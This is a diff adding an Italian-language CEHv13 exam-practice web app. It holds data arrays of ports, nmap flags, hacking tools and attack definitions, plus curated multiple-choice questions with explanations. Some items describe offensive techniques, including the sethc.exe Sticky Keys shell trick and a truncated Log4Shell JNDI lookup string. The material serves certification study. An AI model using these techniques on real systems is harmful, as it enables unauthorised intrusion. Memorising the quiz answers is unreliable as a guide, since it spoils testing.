@@ -1,0 +1,757 @@
+<!DOCTYPE html>
+<html lang="it">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>CEHv13 AI Trainer — Quiz & Lab Simulator</title>
+<style>
+:root{--bg:#0d1117;--panel:#161b22;--panel2:#1c2330;--bd:#30363d;--fg:#e6edf3;--mut:#8b949e;--acc:#2f81f7;--ok:#3fb950;--bad:#f85149;--warn:#d29922}
+*{box-sizing:border-box}
+body{margin:0;font-family:system-ui,Segoe UI,Roboto,sans-serif;background:var(--bg);color:var(--fg);font-size:15px}
+header{background:var(--panel);border-bottom:1px solid var(--bd);padding:12px 18px;display:flex;align-items:center;gap:14px;flex-wrap:wrap;position:sticky;top:0;z-index:10}
+header h1{font-size:17px;margin:0;font-weight:600}
+header .tag{font-size:11px;color:var(--mut);border:1px solid var(--bd);padding:2px 7px;border-radius:12px}
+nav{margin-left:auto;display:flex;gap:6px;flex-wrap:wrap}
+button{font:inherit;cursor:pointer;border-radius:7px;border:1px solid var(--bd);background:var(--panel2);color:var(--fg);padding:8px 13px}
+button:hover{border-color:var(--acc)}
+button.pri{background:var(--acc);border-color:var(--acc);color:#fff;font-weight:600}
+button.active{background:var(--acc);border-color:var(--acc);color:#fff}
+.wrap{max-width:900px;margin:22px auto;padding:0 16px}
+.card{background:var(--panel);border:1px solid var(--bd);border-radius:11px;padding:18px;margin-bottom:14px}
+.grid{display:grid;grid-template-columns:repeat(auto-fill,minmax(230px,1fr));gap:12px}
+.mod{cursor:pointer;transition:.15s}
+.mod:hover{border-color:var(--acc);transform:translateY(-2px)}
+.mod h3{margin:0 0 6px;font-size:15px}
+.mod .meta{color:var(--mut);font-size:12.5px}
+.opt{display:block;width:100%;text-align:left;margin:7px 0;padding:11px 13px;border-radius:8px;border:1px solid var(--bd);background:var(--panel2)}
+.opt:hover{border-color:var(--acc)}
+.opt.sel{border-color:var(--acc)}
+.opt.correct{border-color:var(--ok);background:rgba(63,185,80,.12)}
+.opt.wrong{border-color:var(--bad);background:rgba(248,81,73,.12)}
+.opt .k{display:inline-block;width:22px;font-weight:700;color:var(--mut)}
+.expl{margin-top:12px;padding:12px;border-left:3px solid var(--acc);background:var(--panel2);border-radius:0 8px 8px 0;font-size:14px;line-height:1.5}
+.q-head{display:flex;justify-content:space-between;color:var(--mut);font-size:13px;margin-bottom:10px;flex-wrap:wrap;gap:8px}
+.bar{height:6px;background:var(--panel2);border-radius:4px;overflow:hidden;margin:10px 0}
+.bar>i{display:block;height:100%;background:var(--acc)}
+.row{display:flex;gap:10px;align-items:center;flex-wrap:wrap}
+.spacer{flex:1}
+.mut{color:var(--mut)}
+.big{font-size:40px;font-weight:700}
+.pill{font-size:11px;padding:2px 8px;border-radius:10px;border:1px solid var(--bd);color:var(--mut)}
+.term{background:#000;border:1px solid var(--bd);border-radius:8px;padding:12px;font-family:Consolas,monospace;font-size:13px;white-space:pre-wrap;line-height:1.45;color:#d2d2d2;overflow:auto}
+.term .c{color:#58a6ff}
+.step{border:1px solid var(--bd);border-radius:9px;padding:14px;margin-bottom:12px;background:var(--panel2)}
+.step h4{margin:0 0 6px;font-size:14px}
+.step .num{color:var(--acc);font-weight:700;margin-right:6px}
+input.cmd,input.num{font-family:Consolas,monospace;background:#000;color:#d2d2d2;border:1px solid var(--bd);border-radius:7px;padding:9px}
+input.cmd{width:100%;margin-top:8px}
+input.num{width:90px}
+.hint{font-size:12px;color:var(--warn)}
+.done{color:var(--ok);font-size:13px}
+a.link{color:var(--acc);cursor:pointer}
+select{font:inherit;background:var(--panel2);color:var(--fg);border:1px solid var(--bd);border-radius:7px;padding:8px}
+.flag{font-size:12px;color:var(--mut);margin-top:8px}
+.copy{font-size:12px;padding:4px 9px}
+table.kv td{padding:3px 10px 3px 0;font-size:13.5px}
+</style>
+</head>
+<body>
+<header>
+  <h1>🛡️ CEHv13 AI Trainer</h1>
+  <span class="tag" id="poolTag"></span>
+  <span class="tag" id="statTag"></span>
+  <nav>
+    <button id="nHome" class="active" onclick="go('home')">Home</button>
+    <button id="nQuiz" onclick="go('drillMenu')">Drill</button>
+    <button id="nExam" onclick="go('examMenu')">Esame</button>
+    <button id="nLab" onclick="go('labs')">Laboratori</button>
+    <button id="nSetup" onclick="go('setup')">Setup Lab</button>
+  </nav>
+</header>
+<div class="wrap" id="app"></div>
+
+<script>
+/* =====================================================================
+   FACT BASE (verificato) -> da qui il generatore crea >1000 domande.
+   Domande in inglese come l'esame; spiegazione in italiano.
+   Contenuti ORIGINALI allineati ai domini CEHv13: nessun dump d'esame.
+===================================================================== */
+
+// [servizio, porta]  (porte uniche)
+const PORTS=[["FTP-data",20],["FTP",21],["SSH",22],["Telnet",23],["SMTP",25],["DNS",53],["DHCP server",67],["TFTP",69],["HTTP",80],["Kerberos",88],["POP3",110],["RPC portmapper",111],["NTP",123],["MS RPC endpoint mapper",135],["NetBIOS Name Service",137],["NetBIOS Session Service",139],["IMAP",143],["SNMP",161],["SNMP trap",162],["LDAP",389],["HTTPS",443],["SMB",445],["SMTPS",465],["Syslog",514],["LDAPS",636],["IMAPS",993],["POP3S",995],["MSSQL",1433],["Oracle DB",1521],["MySQL",3306],["RDP",3389],["PostgreSQL",5432],["VNC",5900],["WinRM",5985],["Redis",6379],["IRC",6667],["Memcached",11211],["MongoDB",27017]];
+
+// [flag nmap, significato]
+const FLAGS=[["-sS","perform a TCP SYN (half-open) scan"],["-sT","perform a full TCP connect scan"],["-sU","perform a UDP scan"],["-sN","perform a TCP NULL scan"],["-sF","perform a FIN scan"],["-sX","perform a Xmas scan"],["-sA","perform an ACK scan to map firewall rules"],["-sn","do host discovery only, no port scan"],["-Pn","skip host discovery and treat the host as online"],["-O","enable OS detection"],["-sV","detect service and version"],["-A","enable aggressive scan (OS, version, scripts, traceroute)"],["-p","specify the ports to scan"],["-F","do a fast scan of the top 100 ports"],["-T4","set an aggressive timing template"],["-f","fragment packets to evade inspection"],["-D","use decoy addresses to hide the source"],["-sI","perform an idle (zombie) scan"],["-g","set a custom source port"],["--script","run NSE scripts"],["-oN","save output in normal format"],["-6","scan IPv6 targets"],["-sL","list targets without scanning (list scan)"],["-PR","use ARP ping for discovery"],["-b","perform an FTP bounce scan"],["-v","increase verbosity"]];
+
+// [tool, scopo, dominio]
+const DOMAINS=["Recon","Scanning","Enumeration","Vuln Analysis","System Hacking","Malware","Sniffing","Social Eng","DoS","Session Hijacking","Evasion","Web","Wireless","Mobile","IoT/OT","Cloud","Cryptography","Forensics"];
+const TOOLS=[
+["Nmap","network and port scanning","Scanning"],["Masscan","very fast large-scale port scanning","Scanning"],["Zenmap","Nmap graphical front-end","Scanning"],["Angry IP Scanner","fast IP and port scanning","Scanning"],["Unicornscan","asynchronous port scanning","Scanning"],["hping3","custom TCP/IP packet crafting","Scanning"],["Netdiscover","ARP-based host discovery","Scanning"],
+["Netcraft","web server footprinting and phishing detection","Recon"],["DNSDumpster","DNS and subdomain mapping","Recon"],["Sherlock","username enumeration across social networks","Recon"],["Recon-ng","modular OSINT reconnaissance framework","Recon"],["Maltego","OSINT link analysis and graphing","Recon"],["theHarvester","email, host and subdomain harvesting","Recon"],["Shodan","search engine for Internet-exposed devices","Recon"],["Sublist3r","subdomain enumeration","Recon"],["Amass","attack surface and subdomain mapping","Recon"],["SpiderFoot","automated OSINT collection","Recon"],["FOCA","document metadata analysis","Recon"],["eMailTrackerPro","email header tracing","Recon"],["whois","domain registration lookup","Recon"],["dig","DNS record lookup","Recon"],["dnsrecon","DNS enumeration","Recon"],["Fierce","DNS reconnaissance","Recon"],["ShellGPT","AI assistant that generates recon and attack commands from natural language","Recon"],
+["SnmpWalk","SNMP MIB enumeration","Enumeration"],["Nbtstat","NetBIOS name table enumeration","Enumeration"],["enum4linux","SMB and Samba enumeration","Enumeration"],["smbclient","SMB share access","Enumeration"],["rpcclient","MSRPC enumeration","Enumeration"],["ldapsearch","LDAP directory querying","Enumeration"],["AD Explorer","Active Directory object browsing","Enumeration"],["RPCScan","RPC and NFS enumeration","Enumeration"],["SuperEnum","service enumeration script","Enumeration"],["Global Network Inventory","network asset enumeration","Enumeration"],
+["OpenVAS","vulnerability scanning","Vuln Analysis"],["Nessus","commercial network vulnerability scanning","Vuln Analysis"],["Nikto","web server vulnerability scanning","Vuln Analysis"],["Qualys","cloud-based vulnerability management","Vuln Analysis"],
+["Responder","LLMNR and NBT-NS poisoning to capture NetNTLM hashes","System Hacking"],["CrackMapExec","SMB and AD password spraying and post-exploitation","System Hacking"],["PowerView","Active Directory enumeration via PowerShell","System Hacking"],["Impacket","Python toolkit for network protocol and AD attacks","System Hacking"],["Mimikatz","credential dumping from Windows memory","System Hacking"],["hashcat","GPU-accelerated password cracking","System Hacking"],["John the Ripper","password hash cracking","System Hacking"],["Hydra","online brute-force of network services","System Hacking"],["Medusa","parallel network brute forcer","System Hacking"],["Ncrack","network authentication cracking","System Hacking"],["Ophcrack","rainbow-table Windows password cracking","System Hacking"],["RainbowCrack","rainbow table hash cracking","System Hacking"],["BloodHound","Active Directory attack path analysis","System Hacking"],["Rubeus","Kerberos ticket abuse","System Hacking"],["secretsdump","dump SAM and domain hashes","System Hacking"],["LaZagne","local credential recovery","System Hacking"],["msfvenom","payload generation","System Hacking"],["Metasploit","exploitation framework","System Hacking"],["Empire","PowerShell post-exploitation C2","System Hacking"],
+["njRAT","remote access trojan","Malware"],["JPS Virus Maker","virus creation tool","Malware"],["Hybrid Analysis","online malware sandbox","Malware"],["Detect It Easy","file type and packer identification","Malware"],["IDA","disassembler and decompiler","Malware"],["OllyDbg","binary debugger","Malware"],["Ghidra","reverse engineering suite","Malware"],["TCPView","live TCP and UDP connection monitoring","Malware"],["CurrPorts","open ports and connection monitoring","Malware"],["Process Monitor","process, registry and file activity monitoring","Malware"],
+["Volatility","memory forensics","Forensics"],["Autopsy","digital forensics platform","Forensics"],
+["macof","MAC flooding of the switch CAM table","Sniffing"],["Yersinia","layer-2 attacks such as DHCP starvation","Sniffing"],["Wireshark","packet capture and analysis","Sniffing"],["tcpdump","command-line packet capture","Sniffing"],["Ettercap","MITM and ARP poisoning","Sniffing"],["Bettercap","network MITM attack framework","Sniffing"],["Cain and Abel","sniffing and password recovery","Sniffing"],
+["SET","social engineering and credential harvesting","Social Eng"],["BeEF","browser exploitation framework","Social Eng"],
+["LOIC","denial-of-service flooding tool","DoS"],["HOIC","HTTP denial-of-service tool","DoS"],["UltraDDOS-v2","DDoS traffic generation tool","DoS"],["Anti DDoS Guardian","DDoS detection and mitigation","DoS"],
+["Caido","HTTP proxy for web and session testing","Session Hijacking"],["Hetty","HTTP intercepting proxy","Session Hijacking"],
+["Snort","signature-based IDS and IPS","Evasion"],["Cowrie","SSH and Telnet honeypot","Evasion"],["BITSAdmin","Windows BITS transfer used to evade firewalls","Evasion"],
+["Burp Suite","web application testing proxy","Web"],["OWASP ZAP","web application scanner and spider","Web"],["sqlmap","automated SQL injection","Web"],["Commix","command injection exploitation","Web"],["XSStrike","cross-site scripting detection","Web"],["ffuf","web content fuzzing","Web"],["gobuster","directory and DNS brute forcing","Web"],["WPScan","WordPress vulnerability scanning","Web"],["SmartScanner","web application vulnerability scanning","Web"],["N-Stalker","web application security scanning","Web"],
+["Aircrack-ng","WPA and WEP key cracking","Wireless"],["airodump-ng","wireless packet capture","Wireless"],["aireplay-ng","wireless packet injection and deauthentication","Wireless"],["Kismet","wireless network detection","Wireless"],["Wifite","automated wireless auditing","Wireless"],["Reaver","WPS PIN brute force","Wireless"],
+["PhoneSploit-Pro","Android exploitation over ADB","Mobile"],["AndroRAT","Android RAT that builds an APK backdoor","Mobile"],["MobSF","mobile application security framework","Mobile"],["apktool","APK reverse engineering","Mobile"],["Frida","dynamic instrumentation of apps","Mobile"],["AVG","antivirus protection","Mobile"],
+["Binwalk","firmware analysis","IoT/OT"],
+["AADInternals","Azure AD reconnaissance and attack","Cloud"],["AWS CLI","AWS and S3 management","Cloud"],["Trivy","container image vulnerability scanning","Cloud"],["Pacu","AWS exploitation framework","Cloud"],["ScoutSuite","multi-cloud security auditing","Cloud"],["Prowler","AWS security assessment","Cloud"],["kube-hunter","Kubernetes penetration testing","Cloud"],
+["CyberChef","data encoding, decoding and hashing","Cryptography"],["CryptoForge","file and text encryption","Cryptography"],["VeraCrypt","disk and volume encryption","Cryptography"],["OpenSSL","cryptographic toolkit for keys and certificates","Cryptography"],["GnuPG","encryption and digital signing","Cryptography"],["Steghide","steganography tool","Cryptography"],["OpenStego","steganography with watermarking","Cryptography"],["Snow","whitespace steganography","Cryptography"]
+];
+
+// [attacco, descrizione, categoria]
+const ACATS=["Network","Web","Wireless","Social Eng","System Hacking","Malware","Cryptography","Cloud","Mobile"];
+const ATTACKS=[
+["MAC flooding","overflow the switch CAM table to force fail-open","Network"],["DHCP starvation","exhaust the DHCP address pool","Network"],["ARP poisoning","map the attacker MAC to a victim IP for MITM","Network"],["SYN flood","leave many half-open TCP connections to exhaust the backlog","Network"],["Smurf attack","send ICMP echo to a broadcast with a spoofed source","Network"],["Ping of death","send an oversized or malformed ICMP packet","Network"],["Teardrop","send overlapping IP fragments to crash the target","Network"],["NTLM relay","relay captured NTLM authentication to another host","Network"],["DNS spoofing","forge DNS responses to redirect victims","Network"],["DNS amplification","amplify a DDoS using open DNS resolvers","Network"],
+["Slowloris","hold HTTP connections open with partial headers","Web"],["Session hijacking","take over a valid authenticated session","Web"],["Cross-Site Scripting","inject script that runs in the victim browser","Web"],["SQL injection","inject SQL to manipulate database queries","Web"],["CSRF","force an authenticated user to submit an unwanted request","Web"],["Directory traversal","use ../ sequences to reach files outside the webroot","Web"],["Command injection","inject operating-system commands through input","Web"],["Local file inclusion","include local files through user input","Web"],["Remote file inclusion","include a remote file through user input","Web"],["Server-side request forgery","make the server request an attacker-chosen URL","Web"],["XML external entity","abuse XML parsing to read files or reach internal hosts","Web"],["Insecure deserialization","run code by abusing object deserialization","Web"],["Server-side template injection","inject template syntax to run code","Web"],["Open redirect","abuse a redirect parameter to send users to a malicious site","Web"],["Clickjacking","overlay invisible UI to trick clicks","Web"],["Session fixation","force a known session ID on the victim","Web"],["IDOR","access objects by manipulating a reference value","Web"],
+["Phishing","send a fraudulent message to steal credentials","Social Eng"],["Spear phishing","send phishing aimed at a specific individual","Social Eng"],["Whaling","send phishing aimed at executives","Social Eng"],["Vishing","use voice calls for social engineering","Social Eng"],["Smishing","use SMS for phishing","Social Eng"],["Pharming","redirect users by poisoning DNS or the hosts file","Social Eng"],["Watering hole","compromise a site the targets frequently visit","Social Eng"],["Tailgating","follow an authorized person through access control","Social Eng"],["Dumpster diving","recover information from discarded materials","Social Eng"],["Shoulder surfing","observe credentials as they are entered","Social Eng"],["Baiting","leave infected media to tempt the victim","Social Eng"],["Pretexting","invent a scenario to extract information","Social Eng"],["Typosquatting","register look-alike domains or packages","Social Eng"],
+["Pass-the-hash","authenticate using an NTLM hash without the password","System Hacking"],["Pass-the-ticket","reuse a stolen Kerberos ticket","System Hacking"],["Kerberoasting","crack service tickets of SPN accounts offline","System Hacking"],["AS-REP roasting","crack the AS-REP of accounts without Kerberos preauthentication","System Hacking"],["Golden ticket","forge a TGT using the krbtgt hash","System Hacking"],["Silver ticket","forge a service ticket for a single service","System Hacking"],["DCSync","replicate directory data to pull credentials","System Hacking"],["Password spraying","try a few common passwords across many accounts","System Hacking"],["Credential stuffing","reuse breached credentials against logins","System Hacking"],["Brute force","try every possible combination","System Hacking"],["Dictionary attack","try entries from a wordlist","System Hacking"],["Privilege escalation","gain higher privileges than were granted","System Hacking"],["UAC bypass","evade Windows User Account Control","System Hacking"],["DLL hijacking","plant a malicious DLL that a program loads","System Hacking"],["Buffer overflow","overwrite memory and the return address","System Hacking"],["EternalBlue","exploit the SMBv1 flaw for remote code execution","System Hacking"],["Zerologon","exploit the Netlogon flaw to reset the domain controller password","System Hacking"],
+["Rainbow table","look up hashes in a precomputed table","Cryptography"],["Birthday attack","find a hash collision using probability","Cryptography"],["Padding oracle","decrypt ciphertext by abusing padding error responses","Cryptography"],["Downgrade attack","force the use of a weaker protocol or cipher","Cryptography"],["SSL stripping","downgrade HTTPS to HTTP on the fly","Cryptography"],["Replay attack","resend captured valid messages","Cryptography"],
+["Rogue access point","attach an unauthorized AP to the network","Wireless"],["Evil twin","set up a fake AP impersonating a legitimate SSID","Wireless"],["Deauthentication attack","force a wireless client to disconnect","Wireless"],["WPS attack","brute force the Wi-Fi Protected Setup PIN","Wireless"],["KRACK","reinstall keys by abusing the WPA2 handshake","Wireless"],["Wardriving","search for wireless networks while moving","Wireless"],["Bluesnarfing","steal data from a device over Bluetooth","Wireless"],["Bluejacking","send unsolicited messages over Bluetooth","Wireless"],
+["Ransomware","encrypt files and demand payment","Malware"],["Cryptojacking","hijack resources to mine cryptocurrency","Malware"],["Logic bomb","trigger a malicious action on a condition","Malware"],["Trojan","malware disguised as legitimate software","Malware"],["Worm","self-propagating malware across networks","Malware"],["Rootkit","malware that hides deep in the operating system","Malware"],["Polymorphic malware","change its own code to evade signatures","Malware"],["Fileless malware","operate in memory without writing to disk","Malware"],["Supply chain attack","compromise a trusted vendor or component","Malware"],["Drive-by download","infect a visitor automatically from a web page","Malware"]
+];
+
+// [termine, definizione]
+const TERMS=[
+["Vulnerability","a weakness that can be exploited"],["Exploit","code or a technique that leverages a vulnerability"],["Payload","the code executed after successful exploitation"],["Threat","a potential cause of an unwanted incident"],["Risk","the likelihood and impact of a threat exploiting a weakness"],["Zero-day","a vulnerability with no available patch"],["CVE","an identifier for a specific known vulnerability"],["CVSS","a scoring system for vulnerability severity"],["CWE","a catalog of software weakness types"],["IOC","an indicator of compromise"],["APT","a stealthy long-term threat actor"],["RAT","a remote access trojan"],["Backdoor","covert access that bypasses authentication"],["Keylogger","software that records keystrokes"],["Botnet","a network of compromised machines"],["C2","command-and-control infrastructure"],["Honeypot","a decoy system used to attract attackers"],["IDS","an intrusion detection system"],["IPS","an intrusion prevention system"],["DMZ","a network segment between internal and external zones"],["WAF","a web application firewall"],["VPN","an encrypted tunnel over a public network"],["Hashing","a one-way function producing a fixed-length digest"],["Salting","random data added to input before hashing"],["Encryption","a reversible transformation using a key"],["PKI","a public key infrastructure"],["Digital signature","signing with a private key for authenticity and integrity"],["Nonce","a number used only once"],["Steganography","hiding data within other data"],["Enumeration","extracting resource and user information from a target"],["Footprinting","gathering information about a target"],["Fingerprinting","identifying operating system or service details"],["Banner grabbing","reading service banners to identify software"],["Pivoting","using a compromised host to reach other networks"],["Lateral movement","moving between hosts within a network"],["Persistence","maintaining access across reboots"],["Exfiltration","stealing data out of a network"],["Sandbox","an isolated execution environment"],["Null session","an unauthenticated SMB connection"],["SPN","a service principal name in Kerberos"],["TGT","a ticket granting ticket"],["TGS","a ticket granting service ticket"],["Promiscuous mode","a NIC mode that accepts all frames on the segment"],["Scope","the authorized boundaries of an engagement"],["Rules of engagement","the agreed constraints of a test"],["Black box testing","testing with no prior knowledge"],["White box testing","testing with full knowledge"],["Gray box testing","testing with partial knowledge"],["Red team","an offensive security team"],["Blue team","a defensive security team"],["Purple team","a combined offensive and defensive team"],["Non-repudiation","the inability to deny an action"],["CIA triad","confidentiality, integrity and availability"],["Defense in depth","layered security controls"],["Least privilege","granting only the access that is needed"],["Zero trust","never trust and always verify"],["False positive","an alert for an issue that does not exist"],["False negative","a real issue that was missed"],["SIEM","security information and event management"],["SOC","a security operations center"],["MITRE ATT&CK","a knowledge base of adversary tactics and techniques"],["Cyber kill chain","the stages of a cyberattack"],["Attack surface","the sum of points an attacker can target"],["Attack vector","the path used to reach a target"],["Countermeasure","a control that reduces a risk"],["Hardening","reducing the attack surface of a system"],["Patch","a fix for a software flaw"],["PII","personally identifiable information"],["Data breach","unauthorized access to data"],["Insider threat","a threat originating inside the organization"],["Bug bounty","a reward program for reported vulnerabilities"],["Responsible disclosure","reporting a flaw privately before public release"],["OSINT","intelligence gathered from publicly available sources"],["MFA","authentication using multiple factors"],["SSO","single sign-on across systems"],["SAML","an XML standard for federated authentication"],["OAuth","a delegated authorization framework"],["RADIUS","a centralized authentication protocol"],["TLS","a protocol that encrypts data in transit"],["HSTS","a policy that forces HTTPS connections"],["CSP","a policy that restricts the sources of page content"],["Same-origin policy","a rule isolating content by origin"],["CORS","a mechanism to relax same-origin for chosen origins"],["Initialization vector","random input that varies cipher output"],["Block cipher","a cipher operating on fixed-size blocks"],["Stream cipher","a cipher operating on a continuous stream"],["Perfect forward secrecy","past sessions stay safe even if a long-term key leaks"],["Key stretching","strengthening keys with a slow derivation function"],["Entropy","a measure of randomness"],["Tokenization","replacing data with a non-sensitive token"],["Biometrics","authentication using physical traits"],["Penetration test","an authorized simulated attack"],["Vulnerability assessment","identifying and ranking weaknesses"],["Hotfix","an urgent targeted patch"],["Threat actor","the entity behind an attack"],["Spoofing","impersonating another identity or address"],["Sniffing","capturing traffic on a network"]
+];
+
+// [algoritmo, categoria]  (categorie dal pool fisso)
+const CRYPTO_CATS=["Symmetric cipher","Asymmetric cipher","Hash function","Key exchange","Digital signature / MAC"];
+const CRYPTO=[["AES","Symmetric cipher"],["DES","Symmetric cipher"],["3DES","Symmetric cipher"],["RC4","Symmetric cipher"],["Blowfish","Symmetric cipher"],["Twofish","Symmetric cipher"],["ChaCha20","Symmetric cipher"],["RSA","Asymmetric cipher"],["ECC","Asymmetric cipher"],["ElGamal","Asymmetric cipher"],["Diffie-Hellman","Key exchange"],["DSA","Digital signature / MAC"],["HMAC","Digital signature / MAC"],["MD5","Hash function"],["SHA-1","Hash function"],["SHA-256","Hash function"],["SHA-3","Hash function"],["bcrypt","Hash function"],["PBKDF2","Hash function"],["Argon2","Hash function"]];
+
+/* =============== CURATED scenario questions (originali) =============== */
+const CURATED=[
+{m:"Footprinting",q:"An attacker uses 'site:target.com filetype:pdf'. What is the primary goal?",o:["Port scanning","Harvesting indexed documents from the target domain","DNS zone transfer","Banner grabbing"],a:1,e:"Combinando site: e filetype: si raccolgono documenti indicizzati (metadati, info sensibili) del dominio bersaglio."},
+{m:"Footprinting",q:"Which is a PASSIVE footprinting technique?",o:["Nmap SYN scan","Reviewing the target public job postings","Banner grabbing via Telnet","OS fingerprinting"],a:1,e:"Il footprinting passivo non interagisce col target: leggere annunci di lavoro, social e archivi è passivo; lo scanning è attivo."},
+{m:"Footprinting",q:"Which record type must be queried to find a domain mail servers?",o:["A","MX","CNAME","NS"],a:1,e:"Il record MX (Mail eXchanger) indica i server di posta del dominio."},
+{m:"Footprinting",q:"traceroute works by manipulating which IP field?",o:["TOS","TTL","Fragment offset","Protocol"],a:1,e:"Traceroute incrementa il TTL per far generare ICMP Time Exceeded dai router intermedi, mappando il percorso."},
+{m:"Scanning",q:"What response indicates an OPEN port during a TCP SYN scan?",o:["RST","SYN/ACK","ICMP unreachable","No response"],a:1,e:"SYN/ACK = porta aperta. RST = chiusa. Nessuna risposta/ICMP = filtrata."},
+{m:"Scanning",q:"The Xmas scan sets which TCP flags?",o:["SYN, ACK, RST","FIN, PSH, URG","ACK only","SYN only"],a:1,e:"Xmas scan accende FIN, PSH e URG (il pacchetto è illuminato come un albero di Natale)."},
+{m:"Scanning",q:"An idle (zombie) scan relies on predictable:",o:["TCP sequence numbers","IP ID (IPID) of a zombie host","MAC addresses","DNS cache"],a:1,e:"L'idle scan sfrutta l'incremento prevedibile dell'IPID di un host zombie per scansionare in modo anonimo."},
+{m:"Enumeration",q:"Default read-only SNMP community string is commonly:",o:["admin","public","private","community"],a:1,e:"'public' è la community read-only di default; 'private' è spesso read-write. Enumerabili con snmpwalk."},
+{m:"Enumeration",q:"A DNS zone transfer is requested with which query type?",o:["ANY","AXFR","MX","SOA"],a:1,e:"AXFR richiede il trasferimento completo della zona; se mal configurato espone tutti i record interni."},
+{m:"Enumeration",q:"Which SMTP command can enumerate valid users on a mail server?",o:["HELO","VRFY","DATA","QUIT"],a:1,e:"VRFY (ed EXPN) verificano l'esistenza di utenti/alias, utili per enumerare account validi."},
+{m:"Vuln Analysis",q:"A CVSS base score of 9.1 falls into which severity band?",o:["Low","Medium","High","Critical"],a:3,e:"9.0-10.0 = Critical; 7.0-8.9 High; 4.0-6.9 Medium; 0.1-3.9 Low (CVSS v3)."},
+{m:"Vuln Analysis",q:"A 'false positive' in a vuln scan means:",o:["A real flaw was missed","The scanner reported a flaw that does not exist","The scan timed out","The host was offline"],a:1,e:"Falso positivo = segnalazione di una vulnerabilità inesistente. Falso negativo = vulnerabilità reale non rilevata."},
+{m:"Vuln Analysis",q:"CWE differs from CVE because CWE catalogs:",o:["Specific exploited instances","Types of software weaknesses","Threat actors","Firewall rules"],a:1,e:"CWE elenca i TIPI di debolezza (es. CWE-79 XSS); CVE identifica singole vulnerabilità concrete."},
+{m:"System Hacking",q:"AS-REP Roasting targets accounts that have:",o:["An SPN set","Kerberos pre-authentication disabled","Weak NTLM only","Admin rights"],a:1,e:"Colpisce utenti con 'Do not require Kerberos preauthentication': si ottiene un AS-REP crackabile offline."},
+{m:"System Hacking",q:"Kerberoasting extracts crackable tickets for:",o:["User logon sessions","Service accounts that have an SPN","Machine accounts only","The krbtgt account"],a:1,e:"Si richiede un TGS per account di servizio con SPN; il ticket è cifrato con l'hash del servizio, crackabile offline."},
+{m:"System Hacking",q:"Replacing sethc.exe with cmd.exe abuses which feature?",o:["Sticky Keys","UAC","BitLocker","Task Scheduler"],a:0,e:"Sostituendo sethc.exe (Sticky Keys) si ottiene una shell SYSTEM dalla schermata di login premendo Shift 5 volte."},
+{m:"System Hacking",q:"A password SPRAY attack is characterized by:",o:["Many passwords against one account","One or few common passwords against many accounts","Rainbow tables","Hash collisions"],a:1,e:"Il spraying prova poche password comuni su molti account per evitare il lockout. CrackMapExec lo automatizza."},
+{m:"System Hacking",q:"A buffer overflow typically overwrites which value to hijack execution?",o:["The return address (EIP) on the stack","The DNS cache","The ARP table","The MBR"],a:0,e:"Sovrascrivendo l'indirizzo di ritorno si redirige l'esecuzione verso lo shellcode dell'attaccante."},
+{m:"Malware",q:"A key difference between a virus and a worm is that a worm:",o:["Needs a host file to spread","Self-propagates across networks without user action","Only runs in memory","Cannot be detected"],a:1,e:"Il worm si autoreplica e si propaga da solo; il virus ha bisogno di un file host e di un'azione."},
+{m:"Malware",q:"Static malware analysis means:",o:["Running the sample in a sandbox","Examining the file without executing it","Monitoring network calls at runtime","Dumping registry changes"],a:1,e:"L'analisi statica esamina il binario senza eseguirlo (stringhe, header, disassembly). La dinamica lo esegue."},
+{m:"Sniffing",q:"Promiscuous mode on a NIC means the interface:",o:["Only accepts frames for its own MAC","Accepts all frames on the segment","Blocks broadcast","Encrypts all traffic"],a:1,e:"In modalita promiscua la scheda passa al sistema tutti i frame del segmento: requisito per lo sniffing."},
+{m:"Sniffing",q:"After MAC flooding succeeds, the switch behaves like:",o:["A router","A hub, flooding frames to all ports","A firewall","A bridge that drops traffic"],a:1,e:"Riempita la CAM table, lo switch va in fail-open e inonda il traffico su tutte le porte come un hub."},
+{m:"Social Eng",q:"A targeted phishing email aimed at a specific executive is called:",o:["Spam","Whaling","Smishing","Vishing"],a:1,e:"Whaling è spear phishing rivolto a dirigenti. Smishing via SMS, vishing via voce."},
+{m:"Social Eng",q:"The SET credential harvester works by:",o:["Brute-forcing logins","Cloning a legitimate login page to capture credentials","Sniffing WPA2","Flooding DHCP"],a:1,e:"SET clona una pagina di login; le credenziali inserite dalla vittima vengono catturate."},
+{m:"DoS",q:"A key difference between DoS and DDoS is that DDoS:",o:["Targets only web servers","Comes from many distributed hosts (a botnet)","Uses only UDP","Cannot be mitigated"],a:1,e:"Il DDoS proviene da molte sorgenti distribuite, più potente e difficile da filtrare del DoS da singola sorgente."},
+{m:"DoS",q:"Slowloris is an application-layer DoS because it:",o:["Floods with ICMP","Keeps many HTTP connections open with partial requests","Spoofs ARP","Overflows the CAM table"],a:1,e:"Slowloris mantiene aperte molte connessioni HTTP con richieste parziali, esaurendo le risorse del web server."},
+{m:"Session Hijacking",q:"Session hijacking most commonly steals:",o:["The password hash","A valid session token or cookie","The server private key","The ARP table"],a:1,e:"Rubando il token/cookie valido l'attaccante impersona l'utente autenticato senza la password."},
+{m:"Session Hijacking",q:"The HttpOnly cookie flag mitigates hijacking by:",o:["Encrypting the cookie","Preventing JavaScript from reading the cookie","Expiring it instantly","Binding it to the MAC"],a:1,e:"HttpOnly impedisce l'accesso al cookie via JavaScript, riducendo il furto via XSS."},
+{m:"Evasion",q:"A honeypot main purpose is to:",o:["Block all traffic","Lure and study attackers in a decoy system","Encrypt logs","Load-balance traffic"],a:1,e:"L'honeypot (es. Cowrie) è un'esca che attira gli attaccanti per studiarne le tecniche."},
+{m:"Evasion",q:"A stateful firewall differs from a packet filter because it:",o:["Only checks source IP","Tracks the state of active connections","Fully inspects application payloads","Cannot block ports"],a:1,e:"Il firewall stateful mantiene la tabella delle connessioni e decide in base allo stato della sessione."},
+{m:"Web",q:"The Log4Shell vulnerability is exploited via:",o:["Buffer overflow","A malicious JNDI/LDAP lookup string in logged input","SQL injection","Weak TLS"],a:1,e:"Log4Shell: una stringa come ${jndi:ldap://...} loggata provoca una lookup JNDI che carica codice remoto."},
+{m:"Web",q:"Reflected XSS occurs when:",o:["Script is stored in the DB","User input is returned in the response unsanitized","The server crashes","Cookies are encrypted"],a:1,e:"Nel reflected XSS l'input malevolo è riflesso subito nella risposta ed eseguito nel browser della vittima."},
+{m:"Web",q:"Burp Suite Intruder is typically used for:",o:["Disk encryption","Automated brute-force and fuzzing of request parameters","DNS enumeration","OS fingerprinting"],a:1,e:"Intruder automatizza l'invio di payload (brute force, fuzzing) su posizioni definite nelle richieste."},
